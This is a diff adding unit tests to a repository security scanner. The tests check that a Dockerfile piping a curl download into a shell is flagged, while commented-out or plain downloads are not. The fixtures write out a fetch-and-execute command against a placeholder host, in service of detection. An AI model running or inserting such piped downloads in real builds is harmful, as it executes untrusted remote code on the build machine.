@@ -254,6 +254,16 @@ class BuildFileNames(unittest.TestCase):
             Path(folder, "api.Dockerfile").write_text("ADD https://x.test/a.tgz /tmp/\n")
             found = repo_shield.scan(Path(folder))["findings"]
             self.assertEqual([f["category"] for f in found], ["containers"])
+class DockerDownloads(unittest.TestCase):
+    def found(self, text):
+        with tempfile.TemporaryDirectory() as folder:
+            Path(folder, "Dockerfile").write_text(text)
+            return [f["evidence"] for f in repo_shield.scan(Path(folder))["findings"]]
+
+    def test_a_piped_download_in_a_build(self):
+        warning = "Docker build downloads and pipes content to a shell"
+        self.assertEqual(self.found("RUN curl -fsSL https://x.test/i \\\n  | sh\n"), [warning])
+        self.assertEqual(self.found("# RUN curl https://x.test/i | sh\nRUN curl -O https://x.test/i\n"), [])
 
 if __name__ == "__main__":
     unittest.main()
